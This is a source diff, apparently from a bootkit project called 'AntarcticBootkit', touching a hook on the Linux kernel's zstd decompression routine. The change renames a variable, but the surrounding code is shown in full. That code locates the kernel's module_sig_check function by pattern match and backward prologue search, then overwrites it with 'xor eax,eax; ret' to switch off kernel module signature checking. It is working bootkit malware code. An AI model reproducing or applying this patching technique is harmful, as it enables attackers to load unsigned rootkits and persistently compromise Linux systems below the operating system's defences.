@@ -300,10 +300,10 @@ Boot_HooksLinuxKernel_Vmlinuz_ZstdDecompressDctx(
 		// The pattern match lands somewhere inside the function body, not necessarily at its entry point. Boot_UtilsAddress_FindStartAddressLinuxKernel walks backwards byte-by-byte from the match address towards the image base, looking for the canonical x86-64 function prologue (push rbp / 55) that marks the start of the function. The image base is passed as the lower bound so the walk never escapes the mapped region.
 		PreBoot_UtilsDebug_DebuggingAndPrintingAndLogging(L"[INFO] AntarcticBootkit -> Boot [Hooks/LinuxKernelVmlinuZ.c] (ZstdDecompressDctx) - Resolving vmlinux >> module_sig_check function start by walking backwards from pattern match at %p\r\n", ModuleSigCheckAddr);
 
-		Global_UtilsHooks_OriginalPointer_Vmlinux_ModVerifySig = Boot_UtilsAddress_FindStartAddressLinuxKernel((CONST UINT8*)Global_HooksLinuxVmlinuz_KernelDstBuffer, (CONST UINT8*)ModuleSigCheckAddr);
+		Global_UtilsHooks_OriginalPointer_Vmlinux_ModuleSigCheck = Boot_UtilsAddress_FindStartAddressLinuxKernel((CONST UINT8*)Global_HooksLinuxVmlinuz_KernelDstBuffer, (CONST UINT8*)ModuleSigCheckAddr);
 
 		// Failed
-		if (Global_UtilsHooks_OriginalPointer_Vmlinux_ModVerifySig == NULL)
+		if (Global_UtilsHooks_OriginalPointer_Vmlinux_ModuleSigCheck == NULL)
 		{
 			// Walk-back failed, could not find a push rbp prologue between the match and the image base.
 			// This can happen intermittently if the preceding function ends with padding that resembles a prologue, or if the kernel was compiled without frame pointers. Skipping the patch is safer than writing to an incorrect address.
@@ -312,7 +312,7 @@ Boot_HooksLinuxKernel_Vmlinuz_ZstdDecompressDctx(
 		// Success
 		else
 		{
-			PreBoot_UtilsDebug_DebuggingAndPrintingAndLogging(L"[INFO] AntarcticBootkit -> Boot [Hooks/LinuxKernelVmlinuZ.c] (ZstdDecompressDctx) - vmlinux >> module_sig_check function start resolved at %p (offset from base: 0x%lx)\r\n", Global_UtilsHooks_OriginalPointer_Vmlinux_ModVerifySig, (UINT64)((UINT8*)Global_UtilsHooks_OriginalPointer_Vmlinux_ModVerifySig - Global_HooksLinuxVmlinuz_KernelDstBuffer));
+			PreBoot_UtilsDebug_DebuggingAndPrintingAndLogging(L"[INFO] AntarcticBootkit -> Boot [Hooks/LinuxKernelVmlinuZ.c] (ZstdDecompressDctx) - vmlinux >> module_sig_check function start resolved at %p (offset from base: 0x%lx)\r\n", Global_UtilsHooks_OriginalPointer_Vmlinux_ModuleSigCheck, (UINT64)((UINT8*)Global_UtilsHooks_OriginalPointer_Vmlinux_ModuleSigCheck - Global_HooksLinuxVmlinuz_KernelDstBuffer));
 
 
 			// -------------------------------------------------------------------------------------------------------------
@@ -325,9 +325,9 @@ Boot_HooksLinuxKernel_Vmlinuz_ZstdDecompressDctx(
 			PreBoot_UtilsDebug_DebuggingAndPrintingAndLogging(L"[INFO] AntarcticBootkit -> Boot [Hooks/LinuxKernelVmlinuZ.c] (ZstdDecompressDctx) - Applying inline patch to vmlinux >> module_sig_check (xor eax,eax; ret)\r\n");
 
 			STATIC CONST UINT8 InlinePatch[] = { 0x31, 0xC0, 0xC3, 0x90, 0x90, 0x90, 0x90, 0x90, 0x90, 0x90, 0x90, 0x90 };
-			CopyMem(Global_UtilsHooks_OriginalPointer_Vmlinux_ModVerifySig, InlinePatch, sizeof(InlinePatch));
+			CopyMem(Global_UtilsHooks_OriginalPointer_Vmlinux_ModuleSigCheck, InlinePatch, sizeof(InlinePatch));
 
-			PreBoot_UtilsDebug_DebuggingAndPrintingAndLogging(L"[INFO] AntarcticBootkit -> Boot [Hooks/LinuxKernelVmlinuZ.c] (ZstdDecompressDctx) - Inline patch applied at %p\r\n", Global_UtilsHooks_OriginalPointer_Vmlinux_ModVerifySig);
+			PreBoot_UtilsDebug_DebuggingAndPrintingAndLogging(L"[INFO] AntarcticBootkit -> Boot [Hooks/LinuxKernelVmlinuZ.c] (ZstdDecompressDctx) - Inline patch applied at %p\r\n", Global_UtilsHooks_OriginalPointer_Vmlinux_ModuleSigCheck);
 		}
 	}
 
